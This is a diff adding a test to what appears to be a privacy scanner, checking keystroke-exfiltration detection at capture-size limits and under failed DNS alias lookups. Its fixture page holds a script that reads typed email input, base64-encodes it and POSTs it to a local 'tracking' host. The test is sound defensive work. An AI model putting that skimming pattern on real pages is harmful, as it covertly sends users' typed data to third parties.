@@ -526,6 +526,65 @@ test("Chromium typing counts match receiver logs for refused, sent and repeated 
   }
 });
 
+test("delivered typing envelopes at the capture limit and unreadable sends to unresolved aliases cannot pass", async t => {
+  let port: number;
+  const receipts: { size: number; typed: boolean }[] = [];
+  const server = http.createServer((req, res) => {
+    if (req.method === "POST") {
+      let body = "";
+      req.setEncoding("utf8");
+      req.on("data", chunk => { body += chunk; });
+      req.on("end", () => {
+        receipts.push({ size: body.length, typed: Buffer.from(body, "base64").includes("sblcanary") });
+        res.writeHead(204).end();
+      });
+      return;
+    }
+    const alias = req.url === "/alias";
+    const size = alias ? 68_000 : req.url === "/limit" ? MAX_TRANSIENT_BODY_CHARS : MAX_TRANSIENT_BODY_CHARS - 4;
+    // Shift the canary by a byte so only whole-envelope inspection can match it.
+    res.writeHead(200, { "Content-Type": "text/html" });
+    res.end(`<!doctype html><h1>Contact</h1><input type="email"><script>
+      document.querySelector("input").addEventListener("input", ({target}) => {
+        const value = "x" + target.value;
+        const body = btoa(value.padEnd(${size * 3 / 4}, "."));
+        fetch("http://${alias ? "track.shop.localhost" : "localhost"}:${port}/send", { mode: "no-cors", method: "POST", body });
+      }, { once: true });
+    </script>`);
+  });
+  await new Promise<void>((resolve, reject) => server.once("error", reject).listen(0, "127.0.0.1", resolve));
+  port = (server.address() as { port: number }).port;
+  t.after(async () => {
+    await closeSharedBrowserV3();
+    server.closeAllConnections();
+    await new Promise<void>(resolve => server.close(() => resolve()));
+  });
+  for (const [path, size] of [["below", 63_996], ["limit", 64_000], ["alias", 68_000]] as const) {
+    const host = path === "alias" ? "shop.localhost" : "127.0.0.1";
+    const report = await scanSiteV3(
+      { url: `http://${host}:${port}/${path}`, scrollCheck: false, activeInputProbe: true, policyCheck: false },
+      {
+        allowLoopbackFixture: true, passiveDwellMs: 400, inputDwellMs: 500,
+        resolveCnameChain: async () => { throw new Error("controlled DNS failure"); }
+      }
+    );
+    const arm = report.leadArm;
+    assert.deepEqual(receipts.splice(0), [{ size, typed: true }], path);
+    assert.equal(arm.loadOutcome, "ok");
+    assert.equal(arm.probes.network.status, "complete");
+    assert.equal(arm.keystrokes.fieldsTyped, 1);
+    if (path === "alias") assert.equal(arm.probes.cname.reason, "dns-lookup-failures");
+    const confirmed = path === "below";
+    assert.equal(arm.keystrokes.leaks.length, confirmed ? 1 : 0, path);
+    assert.equal(arm.probes.keystrokes.status, confirmed ? "complete" : "partial", path);
+    assert.deepEqual(evaluateFailOnRulesV3(report, null, ["keystrokes"]).map(v => v.kind),
+      [confirmed ? "policy-violation" : "insufficient-evidence"], path);
+    assert.ok(reportToSarifV3(report).runs[0].results.some(r =>
+      r.ruleId === (confirmed ? "SBL-KEYSTROKE-EXFIL" : "SBL-INCOMPLETE-SCAN")), path);
+    assert.ok(!JSON.stringify(report).includes("sblcanary"));
+  }
+});
+
 test("Chromium sends a canary beyond CDP capture, so the negative is partial and a separate hit survives", async (t) => {
   let port: number;
   let oversizedWithCanary = 0;
